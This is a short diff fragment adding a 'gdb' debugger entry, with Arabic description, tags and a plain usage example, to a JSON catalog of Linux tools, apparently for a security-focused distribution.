+    "reverse",
+    "decompiler",
+    "هندسة",
+    "كود"
+   ]
+  },
+  {
+   "id": "gdb",
+   "cmd": "gdb",
+   "pkg": "gdb",
+   "cat": "forensics",
+   "lvl": 3,
+   "ar": "الديباجر",
+   "desc": "الديباجر الأساسي في لينكس، وبيجي في النظام بإضافات جاهزة لتحليل الثغرات وبناء الـexploit.",
+   "example": "gdb ./binary",
+   "tags": [
+    "debug",
+    "exploit dev",
+    "ديباج",
+    "ثغرات"
+   ]
+  }
+ ]
+}
